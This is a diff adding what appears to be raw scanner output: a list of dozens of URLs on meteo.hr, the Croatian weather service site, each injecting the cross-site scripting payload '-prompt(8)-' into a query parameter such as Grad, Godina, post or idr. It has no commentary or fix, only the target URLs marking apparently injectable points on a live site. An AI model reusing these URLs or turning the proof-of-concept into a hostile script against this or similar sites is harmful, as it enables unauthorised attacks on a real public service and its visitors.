@@ -1,0 +1,144 @@
+URL: http://www.meteo.hr/naslovnica_aktpod.php?tab=FUZZ&sat=%27-prompt%288%29-%27&sat_prije=FUZZ&prikaz=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://www.meteo.hr/naslovnica_aktpod.php?tab=FUZZ&sat=FUZZ&sat_prije=FUZZ&prikaz=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Grad=%27-prompt%288%29-%27&Godina=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Grad=FUZZ&Godina=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/naslovnica_radarska-slika.php?tab=FUZZ&idr=%27-prompt%288%29-%27&param=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/naslovnica_radarska-slika.php?tab=FUZZ&idr=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/naslovnica_radarska-slika_e.php?tab=FUZZ&idr=%27-prompt%288%29-%27&param=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima_e.php?Godina=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/naslovnica_radarska-slika_e.php?tab=FUZZ&idr=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Godina=%27-prompt%288%29-%27&Mjesec=FUZZ&el=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27&id_komp=FUZZ&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=FUZZ&id_komp=%27-prompt%288%29-%27&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka_e.php?section=FUZZ&post=%27-prompt%288%29-%27&id_komp=FUZZ&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka_e.php?section=FUZZ&post=FUZZ&id_komp=%27-prompt%288%29-%27&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/klima_e.php?Grad=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima_e.php?Godina=%27-prompt%288%29-%27&Mjesec=FUZZ&el=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/naslovnica_radarska-slika.php?tab=FUZZ&idr=%27-prompt%288%29-%27&param=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka_e.php?section=FUZZ&post=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/klima.php?Godina=%27-prompt%288%29-%27&Mjesec=FUZZ&el=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://www.meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27&id_komp=FUZZ&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://www.meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=FUZZ&id_komp=%27-prompt%288%29-%27&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27&id_komp=FUZZ&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=FUZZ&id_komp=%27-prompt%288%29-%27&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27&fbclid=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/naslovnica_aktpod.php?tab=FUZZ&sat=%27-prompt%288%29-%27&sat_prije=FUZZ&prikaz=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Grad=%27-prompt%288%29-%27&scenarij=FUZZ&Val=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/naslovnica_aktpod.php?tab=FUZZ&sat=FUZZ&sat_prije=FUZZ&prikaz=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Grad=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/naslovnica_aktpod.php?tab=FUZZ&sat=%27-prompt%288%29-%27&sat_prije=FUZZ&prikaz=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka.php?section=FUZZ&post=%27-prompt%288%29-%27&fbclid=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima_e.php?Grad=%27-prompt%288%29-%27&Godina=FUZZ&Mjesec=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima_e.php?Grad=FUZZ&Godina=%27-prompt%288%29-%27&Mjesec=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima_e.php?Grad=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka.php?komp=FUZZ&section=FUZZ&post=%27-prompt%288%29-%27&id_komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka.php?komp=FUZZ&section=FUZZ&post=FUZZ&id_komp=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima_e.php?Godina=%27-prompt%288%29-%27&MjesecSezona=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/naslovnica_aktpod.php?tab=FUZZ&sat=FUZZ&sat_prije=FUZZ&prikaz=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Godina=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka_e.php?section=FUZZ&post=%27-prompt%288%29-%27&id_komp=FUZZ&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Godina=%27-prompt%288%29-%27&MjesecSezona=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka_e.php?section=FUZZ&post=FUZZ&id_komp=%27-prompt%288%29-%27&komp=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Grad=%27-prompt%288%29-%27&Godina=FUZZ&Mjesec=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/klima.php?Grad=FUZZ&Godina=%27-prompt%288%29-%27&Mjesec=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: http://meteo.hr/klima.php?Godina=%27-prompt%288%29-%27&MjesecSezona=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/naslovnica_radarska-slika_e.php?tab=FUZZ&idr=%27-prompt%288%29-%27&param=FUZZ
+PAYLOAD: '-prompt(8)-'
+
+URL: https://meteo.hr/kvaliteta_zraka_e.php?section=FUZZ&post=%27-prompt%288%29-%27
+PAYLOAD: '-prompt(8)-'
+
